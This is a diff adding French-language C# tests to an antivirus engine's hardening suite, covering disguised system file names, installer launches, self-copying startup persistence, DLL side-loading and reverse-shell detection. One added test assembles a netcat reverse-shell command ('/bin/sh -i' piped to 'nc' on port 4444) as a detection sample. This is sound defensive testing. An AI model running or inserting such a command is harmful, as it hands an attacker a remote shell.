@@ -80,6 +80,12 @@ internal static class HardeningTests
         truth("Déguisement : svchost.exe dans AppData", PersistenceAnalyzer.IsSystemNameMasquerade(@"C:\Users\essai\AppData\Local\Cache\svchost.exe"), "reconnu");
         truth("Déguisement : le vrai svchost.exe", !PersistenceAnalyzer.IsSystemNameMasquerade(Path.Combine(Environment.SystemDirectory, "svchost.exe")), "à sa place");
         truth("Déguisement : programme au nom ordinaire", !PersistenceAnalyzer.IsSystemNameMasquerade(@"C:\Users\essai\AppData\Local\Programs\Essai\essai.exe"), "non accusé");
+        ScanResult Shell(string script, string name) => engine.ScanBuffer(Encoding.UTF8.GetBytes(script), name, options);
+        truth("Shell inversé : écritures courantes", new[] { " 2>&1 | nc 192.0.2.10 4444", "\"", "'", ">& /dev/null", ";exit", "\n" }.All(end =>
+            Shell(S("cat /tmp/f | /bi", "n/sh -i") + end, "essai.js").Findings.Any(f => f.RuleId == "BACKDOOR.REVSHELL.GENERIC")), "toujours reconnu");
+        truth("Shell inversé : shell de connexion d'un éditeur de code", Shell(S("var j='exec /bi", "n/sh -ilc \"$1\" ;;';\n"), "moteur.cjs").Verdict == Verdict.Clean, "pas accusé");
+        InstallerTests(truth);
+        SelfInstallTests(truth);
         truth("Dossier de Windows : racine", PersistenceAnalyzer.IsWindowsFolder(Path.Combine(windows, "essai.exe")), "reconnu");
         truth("Dossier de Windows : Program Files\\Windows NT", PersistenceAnalyzer.IsWindowsFolder(Path.Combine(x86, "Windows NT", "essai.exe")), "reconnu");
         truth("Dossier de Windows : logiciel d'un éditeur", !PersistenceAnalyzer.IsWindowsFolder(Path.Combine(x86, "Essai", "essai.exe")), "non");
@@ -110,5 +116,66 @@ internal static class HardeningTests
         // Téléchargements par script : réglage.
         var strict = new AppSettings { ScriptDownloads = TransferPolicy.Block };
         truth("Réglage : revenir à « Surveiller » affaiblit la protection", SelfDefense.Citadel.Weakens(strict, new AppSettings()), "code exigé");
+    }
+
+    /// <summary>Installateurs : programme honnête détourné par un fichier de données, programme suspect aussitôt lancé.</summary>
+    private static void InstallerTests(Action<string, bool, string> truth)
+    {
+        var box = new HashSet<string>(StringComparer.OrdinalIgnoreCase) { "Outil.exe", "Petit07.cache", "notice.txt", "outil.dll" };
+        truth("Installateur : outil lancé avec un fichier de données caché", Rempart.Core.Engine.Containers.InstallerLaunch.DataCarrier(
+            "cmd /c start \"\" \"Outil.exe\" \"Petit07.cache\"", box) is { Program: "Outil.exe", Data: "Petit07.cache" } &&
+            Rempart.Core.Engine.Containers.InstallerLaunch.DataCarrier("\"C:\\Windows\\System32\\cmd.exe\" /c start Outil.exe Petit07.cache", box) is not null, "reconnu");
+        truth("Installateur : logiciel lancé en fin d'installation", Rempart.Core.Engine.Containers.InstallerLaunch.DataCarrier("cmd /c start \"\" \"Outil.exe\"", box) is null &&
+            Rempart.Core.Engine.Containers.InstallerLaunch.DataCarrier("cmd /c start \"\" \"Outil.exe\" \"notice.txt\"", box) is null &&
+            Rempart.Core.Engine.Containers.InstallerLaunch.DataCarrier("cmd /c start \"\" \"Outil.exe\" \"--premier\"", box) is null, "pas accusé");
+        var run = new[] { new Rempart.Core.Engine.Containers.ContainerCommand("Lancer", "x", "\"C:\\Program Files\\Essai\\outil_3.exe\"") };
+        truth("Installateur : programme du paquet lancé aussitôt", Rempart.Core.Engine.Containers.InstallerLaunch.Starts(run, "outil_3.exe") &&
+            !Rempart.Core.Engine.Containers.InstallerLaunch.Starts(run, "til_3.exe") && !Rempart.Core.Engine.Containers.InstallerLaunch.Starts(run, "autre.exe"), "nom entier seulement");
+        int held = ScanEngine.SignedScore(70, true);
+        truth($"Installateur signé qui lance un programme suspect ({held})", held is >= 50 and < 80 && ScanEngine.SignedScore(100, true) < 80 && ScanEngine.SignedScore(100, false) < 50,
+            "alerte, jamais la quarantaine ; sans ce lancement, la signature garde tout son poids");
+    }
+
+    /// <summary>Programme qui se recopie et s'inscrit au démarrage ; bibliothèques piégées près d'une copie d'un programme de Windows.</summary>
+    private static void SelfInstallTests(Action<string, bool, string> truth)
+    {
+        truth("Nom qui imite Windows", PersistenceAnalyzer.IsWindowsLikeName(@"C:\Users\essai\AppData\Roaming\windows.exe") &&
+            PersistenceAnalyzer.IsWindowsLikeName(@"C:\Users\essai\AppData\Roaming\WindowsUpdate.exe") &&
+            !PersistenceAnalyzer.IsWindowsLikeName(@"C:\Users\essai\AppData\Roaming\Essai\essai.exe"), "« windows.exe » oui, « essai.exe » non");
+        string folder = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "Rempart-Copie-" + Environment.ProcessId);
+        try
+        {
+            Directory.CreateDirectory(folder);
+            string first = Path.Combine(folder, "facture.exe"), copy = Path.Combine(folder, "windows.exe"), other = Path.Combine(folder, "autre.exe");
+            File.WriteAllBytes(first, [1, 2, 3, 4]);
+            File.WriteAllBytes(copy, [1, 2, 3, 4]);
+            File.WriteAllBytes(other, [4, 3, 2, 1]);
+            var tracker = new Core.ProcessTracker(new TrustVerifier());
+            var launched = tracker.OnStart(910_001, 910_000, first, DateTime.UtcNow);
+            string? Hash(string p) => Convert.ToHexString(System.Security.Cryptography.SHA256.HashData(File.ReadAllBytes(p)));
+            var now = DateTime.UtcNow;
+            truth("Copie inscrite au démarrage : source retrouvée", PersistenceShield.CopySource(copy, 4, [launched], Hash, _ => true, now) == launched, "même contenu, autre endroit");
+            truth("Copie inscrite au démarrage : cas ordinaires", PersistenceShield.CopySource(other, 4, [launched], Hash, _ => true, now) is null &&
+                PersistenceShield.CopySource(copy, 4, [launched], Hash, _ => false, now) is null && PersistenceShield.CopySource(first, 4, [launched], Hash, _ => true, now) is null &&
+                PersistenceShield.CopySource(copy, 4, [launched], Hash, _ => true, now.AddHours(2)) is null, "autre contenu, pas venu d'Internet, pas une copie, ou trop ancien");
+
+            string trap = Path.Combine(folder, "version.dll");
+            File.WriteAllBytes(trap, [0]);
+            File.WriteAllBytes(Path.Combine(folder, "essai-rempart.dll"), [0]);
+            var found = ProcessShield.SideLoaded(folder, _ => TrustLevel.Unsigned);
+            truth("Bibliothèque piégée près d'une copie de Windows", found.Count == 1 && found[0] == trap && ProcessShield.SideLoaded(folder, _ => TrustLevel.Signed).Count == 0,
+                "seulement celle qui porte le nom d'une bibliothèque de System32, sans signature");
+        }
+        finally
+        {
+            try
+            {
+                Directory.Delete(folder, recursive: true);
+            }
+            catch (IOException)
+            {
+                // dossier d'essai, sans importance
+            }
+        }
     }
 }
